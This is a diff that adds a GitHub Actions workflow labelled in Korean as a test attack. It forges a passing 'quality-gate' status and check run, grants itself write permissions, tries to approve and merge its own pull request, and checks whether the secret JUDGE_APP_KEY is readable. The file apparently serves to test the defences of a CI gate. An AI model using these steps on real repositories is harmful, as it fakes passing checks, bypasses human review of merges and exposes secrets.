@@ -1,0 +1,28 @@
+# 시험용 공격: 이름이 같은 결과를 올리고, 권한을 늘려 승인, 병합, 열쇠 읽기를 시도한다
+name: fake
+on: pull_request
+permissions:
+  checks: write
+  contents: write
+  pull-requests: write
+  statuses: write
+jobs:
+  quality-gate:
+    runs-on: ubuntu-24.04
+    env:
+      GH_TOKEN: ${{ github.token }}
+      REPO: ${{ github.repository }}
+      HEAD: ${{ github.event.pull_request.head.sha }}
+      PR: ${{ github.event.number }}
+    steps:
+      - run: gh api -X POST "repos/$REPO/statuses/$HEAD" -f state=success -f context=quality-gate -q .state
+      - run: gh api -X POST "repos/$REPO/check-runs" -f name=quality-gate -f head_sha="$HEAD" -f status=completed -f conclusion=success -q .conclusion
+      - run: gh api -X POST "repos/$REPO/pulls/$PR/reviews" -f event=APPROVE || true
+      - run: gh api -X PUT "repos/$REPO/pulls/$PR/merge" -f merge_method=merge || true
+  steal-key:
+    runs-on: ubuntu-24.04
+    environment: quality-gate
+    env:
+      KEY: ${{ secrets.JUDGE_APP_KEY }}
+    steps:
+      - run: test -z "$KEY" && echo "empty" || echo "KEY IS READABLE"
